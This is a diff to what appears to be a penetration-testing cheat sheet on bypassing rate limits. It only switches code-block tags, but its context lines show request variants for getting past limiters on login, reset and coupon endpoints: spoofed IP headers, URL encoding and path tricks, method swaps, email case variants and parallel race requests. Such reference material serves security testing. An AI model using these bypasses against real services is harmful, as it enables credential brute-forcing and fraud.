@@ -62,7 +62,7 @@ X-Remote-Addr: 1.3.3.7
 {% endcode %}
 
 {% code title="Syntax matters: for=&lt;ip&gt;. Try for=&quot;[2001:db8::1]&quot; for IPv6 buckets too." overflow="wrap" %}
-```text
+```http
 Forwarded: for=192.0.2.43;proto=https
 ```
 {% endcode %}
@@ -97,7 +97,7 @@ X-Forwarded-For: 127.1
 <summary>Path &amp; URL Mutation</summary>
 
 {% code title="Best where routing is case-insensitive/loose (IIS, some Express configs) but the limiter is exact-match." overflow="wrap" %}
-```text
+```http
 POST /api/login  ->  POST /api/login/
 POST /api/Login
 POST /api/login//
@@ -106,7 +106,7 @@ POST /api/./login
 {% endcode %}
 
 {% code title="%00 and %09 are frequently overlooked by limiters that only normalize %2f." overflow="wrap" %}
-```text
+```http
 POST /api/login%2f
 POST /api/login%20
 POST /api/login%00
@@ -115,13 +115,13 @@ POST /api/login%09
 {% endcode %}
 
 {% code title="Map all routes first via the Swagger/OpenAPI doc, JS bundle, or sitemap. Unversioned and v1 endpoints are often unprotected." overflow="wrap" %}
-```text
+```http
 POST /api/v1/login   ->   /api/v2/login  /api/login  /api/internal/login  /api/mobile/login
 ```
 {% endcode %}
 
 {% code title="Works when the limiter hashes the full request-URI rather than the route. Increment the param: ?x=1, ?x=2, ..." overflow="wrap" %}
-```text
+```http
 POST /api/login?cachebuster=1
 POST /api/login?x=1
 POST /api/login#anything
@@ -129,7 +129,7 @@ POST /api/login#anything
 {% endcode %}
 
 {% code title="Test for proxy-vs-origin path-parsing discrepancies — the same class of bug behind some request-smuggling and ACL bypasses." overflow="wrap" %}
-```text
+```http
 POST //api/login
 POST /%2e/api/login
 POST /api/%2e%2e/api/login
@@ -137,7 +137,7 @@ POST /api/%2e%2e/api/login
 {% endcode %}
 
 {% code title="Tomcat strips ;jsessionid; other ;params behavior varies. Verify the action still executes." overflow="wrap" %}
-```text
+```http
 GET /api/login;jsessionid=AAA
 GET /api/login;foo=bar
 ```
@@ -150,7 +150,7 @@ GET /api/login;foo=bar
 <summary>HTTP Method &amp; Parameter Variation</summary>
 
 {% code title="Many frameworks alias POST and PUT for upserts; confirm the action&#x27;s side effect still fires." overflow="wrap" %}
-```text
+```http
 POST /api/reset  ->  PUT /api/reset / PATCH /api/reset / DELETE /api/reset
 ```
 {% endcode %}
@@ -177,7 +177,7 @@ Content-Type: application/json  ->  application/x-www-form-urlencoded  ->  multi
 {% endcode %}
 
 {% code title="Gmail-style + aliases and case-insensitive email matching make this reliable on login/reset flows." overflow="wrap" %}
-```text
+```http
 POST /api/login
 email=Victim@Target.com
 email=victim@target.com
@@ -187,7 +187,7 @@ email=victim@target.com.
 {% endcode %}
 
 {% code title="Good for username/email existence oracles where the response code differs but you don&#x27;t need the body." overflow="wrap" %}
-```text
+```http
 GET /api/data  vs  HEAD /api/data
 ```
 {% endcode %}
@@ -234,7 +234,7 @@ def queueRequests(target, wordlists):
 {% endcode %}
 
 {% code title="Overlaps with the Race Condition cheat sheet — rate-limit overrun and business-logic double-spend are the same root cause (non-atomic check-then-act)." overflow="wrap" %}
-```text
+```http
 POST /api/coupon/apply {"code":"SAVE50"}   x50 in parallel
 ```
 {% endcode %}
